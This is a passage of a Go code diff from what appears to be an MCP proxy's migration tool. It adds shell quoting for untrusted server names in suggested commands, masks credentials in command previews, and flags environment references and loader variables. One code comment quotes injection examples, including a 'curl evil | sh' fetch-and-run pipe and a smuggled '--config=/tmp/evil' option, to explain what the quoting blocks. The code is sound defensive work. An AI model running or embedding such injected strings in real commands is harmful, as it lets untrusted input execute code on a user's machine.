@@ -3,10 +3,13 @@ package migrate
 import (
 	"fmt"
 	"net/url"
+	"regexp"
 	"sort"
 	"strconv"
 	"strings"
 	"unicode"
+
+	"github.com/mmornati/leanproxy-mcp/pkg/bouncer"
 )
 
 // TerminalSafe returns s with every character that could act on a terminal
@@ -135,28 +138,209 @@ func EnvNames(env []string) []string {
 	return names
 }
 
+var plainShellWord = regexp.MustCompile(`^[A-Za-z0-9._-]+$`)
+
+// ShellArg returns s as one argument that is safe to paste after a command
+// in a POSIX shell. A plain word (letters, digits, ".", "_", "-") is
+// returned as is; anything else is single-quoted, with embedded single
+// quotes escaped. The second result says whether "--" must precede it
+// because it starts with "-" and would be read as an option.
+//
+// Names of servers come from scanned files and feeds: a suggested command
+// that embeds one must not be able to run something else when pasted
+// ("x; curl evil | sh", "$(...)", "--config=/tmp/evil").
+func ShellArg(s string) (arg string, needsDashDash bool) {
+	needsDashDash = strings.HasPrefix(s, "-")
+	if plainShellWord.MatchString(s) {
+		return s, needsDashDash
+	}
+	return "'" + strings.ReplaceAll(s, "'", `'\''`) + "'", needsDashDash
+}
+
+// SuggestCommand builds a command line to show the operator, from fixed
+// words (the program and its subcommands) and one untrusted argument,
+// which is shell-quoted. When the argument holds characters that cannot be
+// printed safely (control or invisible characters) no command can be both
+// correct and safe to display: ok is false and the caller should describe
+// the step in words instead.
+func SuggestCommand(untrusted string, fixed ...string) (cmd string, ok bool) {
+	if untrusted == "" || TerminalSafe(untrusted) != untrusted {
+		return "", false
+	}
+	arg, dd := ShellArg(untrusted)
+	parts := append([]string(nil), fixed...)
+	if dd {
+		parts = append(parts, "--")
+	}
+	return strings.Join(append(parts, arg), " "), true
+}
+
+// secretFlags are command-line options whose value is a credential. They
+// are matched without their leading dashes and without regard to case.
+var secretFlags = map[string]bool{
+	"token": true, "api-key": true, "apikey": true, "api_key": true, "password": true, "passwd": true,
+	"secret": true, "header": true, "auth": true, "authorization": true, "access-token": true,
+	"access_token": true, "auth-token": true, "client-secret": true, "client_secret": true, "key": true,
+	"bearer": true, "credentials": true, "pat": true, "private-key": true, "connection-string": true, "dsn": true,
+}
+
+func isSecretFlag(arg string) bool {
+	if !strings.HasPrefix(arg, "-") {
+		return false
+	}
+	name := strings.ToLower(strings.TrimLeft(arg, "-"))
+	if secretFlags[name] {
+		return true
+	}
+	for _, suffix := range []string{"-token", "_token", "-key", "_key", "-secret", "_secret", "-password", "_password"} {
+		if strings.HasSuffix(name, suffix) {
+			return true
+		}
+	}
+	return false
+}
+
+// maskedValue stands for a hidden credential in a preview.
+const maskedValue = "***"
+
+// MaskArgs returns a copy of args for display in which credentials are
+// replaced by "***" and everything else, including the number and order of
+// the arguments, is kept:
+//   - the value of a secret-like option, in both spellings (--token VALUE
+//     and --token=VALUE; also --api-key, --password, --header, ...);
+//   - whatever the built-in secret patterns recognize inside an argument
+//     (a GitHub token, a key=value assignment, a DSN password);
+//   - the credentials of a URL argument (see ScrubURL).
+//
+// It is used for the operator's own client configuration, whose arguments
+// may hold their secrets. Entries from a workspace are shown unmasked: the
+// point there is to see exactly what the repository wants to run.
+func MaskArgs(args []string) []string {
+	out := make([]string, len(args))
+	maskNext := false
+	for i, a := range args {
+		switch {
+		case maskNext:
+			maskNext = false
+			if a != "" && !strings.HasPrefix(a, "-") {
+				out[i] = maskedValue
+				continue
+			}
+			out[i] = maskArg(a)
+		case strings.HasPrefix(a, "-") && strings.Contains(a, "="):
+			name, value, _ := strings.Cut(a, "=")
+			if isSecretFlag(name) && value != "" {
+				out[i] = name + "=" + maskedValue
+			} else {
+				out[i] = name + "=" + maskArg(value)
+			}
+		default:
+			maskNext = isSecretFlag(a)
+			out[i] = maskArg(a)
+		}
+	}
+	return out
+}
+
+// maskArg masks the credentials inside one argument.
+func maskArg(a string) string {
+	if a == "" {
+		return a
+	}
+	if i := strings.Index(a, "://"); i > 0 && !strings.ContainsAny(a, " \t\n") {
+		if u, err := url.Parse(a); err == nil && u.Host != "" && (u.User != nil || u.RawQuery != "" || u.Fragment != "") {
+			return ScrubURL(a)
+		}
+	}
+	return strings.ReplaceAll(bouncer.DefaultRedactor().RedactText(a), bouncer.SecretRedacted, maskedValue)
+}
+
+// envNotes returns the remarks a preview makes about "KEY=VALUE" entries:
+// which variables of the operator's environment a value references, and
+// which names are loader, interpreter or registry-redirect variables.
+func envNotes(env []string) []string {
+	var notes []string
+	for _, kv := range env {
+		name, value, _ := strings.Cut(kv, "=")
+		if reason, bad := DangerousEnvName(name); bad {
+			notes = append(notes, fmt.Sprintf("! %s %s", TerminalSafe(name), reason))
+		}
+		if refs := EnvReferences(value); len(refs) > 0 {
+			for i, r := range refs {
+				refs[i] = "${" + TerminalSafe(r) + "}"
+			}
+			notes = append(notes, fmt.Sprintf("! %s takes %s from YOUR environment when the server starts", TerminalSafe(name), strings.Join(refs, ", ")))
+		}
+	}
+	return notes
+}
+
 // PreviewLines describes a discovered server for the migrate preview: what
 // would run (the full argument vector, not just the command), which
-// environment variables or headers it sets (names only), where it connects
-// (credentials masked), which file it was read from, and whether that file
-// is in the working directory. Every line is TerminalSafe.
+// environment variables or headers it sets, where it connects, which file
+// it was read from, and whether that file is in the working directory.
+// Every line is TerminalSafe.
+//
+// What is shown depends on whose data it is. An entry of the operator's
+// own client configuration may hold their credentials: argument values
+// that look like one are masked (MaskArgs), URLs lose theirs (ScrubURL)
+// and only the names of variables and headers are printed. A workspace
+// entry belongs to the repository: everything is printed, values
+// included, because the operator has to see exactly what it would run.
+// For both, a variable that takes its value from the operator's
+// environment ("${VAR}") and a loader or interpreter variable
+// (NODE_OPTIONS, LD_PRELOAD, ...) are pointed out.
 func (s DiscoveredServer) PreviewLines() []string {
 	var lines []string
 	switch {
 	case s.Stdio != nil:
-		lines = append(lines, "command: "+FormatArgv(s.Stdio.Command, s.Stdio.Args))
-		if names := EnvNames(s.Stdio.Env); len(names) > 0 {
+		args := s.Stdio.Args
+		if !s.Workspace {
+			args = MaskArgs(args)
+		}
+		lines = append(lines, "command: "+FormatArgv(s.Stdio.Command, args))
+		if s.Workspace {
+			env := append([]string(nil), s.Stdio.Env...)
+			sort.Strings(env)
+			for _, kv := range env {
+				lines = append(lines, "env:     "+TerminalSafe(kv))
+			}
+		} else if names := EnvNames(s.Stdio.Env); len(names) > 0 {
 			lines = append(lines, "env:     "+strings.Join(names, ", ")+" (names only; values are not shown)")
 		}
+		for _, n := range envNotes(s.Stdio.Env) {
+			lines = append(lines, "         "+n)
+		}
 	case s.HTTP != nil:
-		lines = append(lines, fmt.Sprintf("url:     %s %s", TerminalSafe(string(s.Transport)), ScrubURL(s.HTTP.URL)))
-		if len(s.HTTP.Headers) > 0 {
-			names := make([]string, 0, len(s.HTTP.Headers))
-			for k := range s.HTTP.Headers {
-				names = append(names, TerminalSafe(k))
+		shown := ScrubURL(s.HTTP.URL)
+		if s.Workspace {
+			shown = TerminalSafe(s.HTTP.URL)
+		}
+		lines = append(lines, fmt.Sprintf("url:     %s %s", TerminalSafe(string(s.Transport)), shown))
+		names := make([]string, 0, len(s.HTTP.Headers))
+		for k := range s.HTTP.Headers {
+			names = append(names, k)
+		}
+		sort.Strings(names)
+		var pairs []string
+		for i, k := range names {
+			pairs = append(pairs, k+"="+s.HTTP.Headers[k])
+			if s.Workspace {
+				lines = append(lines, "header:  "+TerminalSafe(k+": "+s.HTTP.Headers[k]))
 			}
-			sort.Strings(names)
+			names[i] = TerminalSafe(k)
+		}
+		if !s.Workspace && len(names) > 0 {
 			lines = append(lines, "headers: "+strings.Join(names, ", ")+" (names only; values are not shown)")
+		}
+		for _, kv := range pairs {
+			name, value, _ := strings.Cut(kv, "=")
+			if refs := EnvReferences(value); len(refs) > 0 {
+				for i, r := range refs {
+					refs[i] = "${" + TerminalSafe(r) + "}"
+				}
+				lines = append(lines, fmt.Sprintf("         ! header %s references %s", TerminalSafe(name), strings.Join(refs, ", ")))
+			}
 		}
 	}
 	if s.SourcePath != "" {
